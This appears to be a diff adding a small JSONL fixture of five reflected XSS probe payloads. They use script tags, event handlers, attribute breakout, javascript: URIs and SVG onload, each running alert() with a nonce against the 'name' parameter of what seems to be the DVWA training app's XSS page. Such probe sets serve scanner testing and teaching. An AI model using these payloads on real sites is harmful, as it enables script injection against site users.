@@ -1,0 +1,5 @@
+{"path": "/vulnerabilities/xss_r/", "method": "GET", "location": "query", "param": "name", "raw": "<script>alert('{nonce}')</script>", "decoded": "<script>alert('{nonce}')</script>", "family": "script"}
+{"path": "/vulnerabilities/xss_r/", "method": "GET", "location": "query", "param": "name", "raw": "<img src=x onerror=\"alert('{nonce}')\">", "decoded": "<img src=x onerror=\"alert('{nonce}')\">", "family": "event"}
+{"path": "/vulnerabilities/xss_r/", "method": "GET", "location": "query", "param": "name", "raw": "\" onmouseover=\"alert('{nonce}')\" x=\"", "decoded": "\" onmouseover=\"alert('{nonce}')\" x=\"", "family": "attribute"}
+{"path": "/vulnerabilities/xss_r/", "method": "GET", "location": "query", "param": "name", "raw": "<a href=\"javascript:alert('{nonce}')\">click</a>", "decoded": "<a href=\"javascript:alert('{nonce}')\">click</a>", "family": "javascript_uri"}
+{"path": "/vulnerabilities/xss_r/", "method": "GET", "location": "query", "param": "name", "raw": "<svg onload=\"alert('{nonce}')\">", "decoded": "<svg onload=\"alert('{nonce}')\">", "family": "svg"}
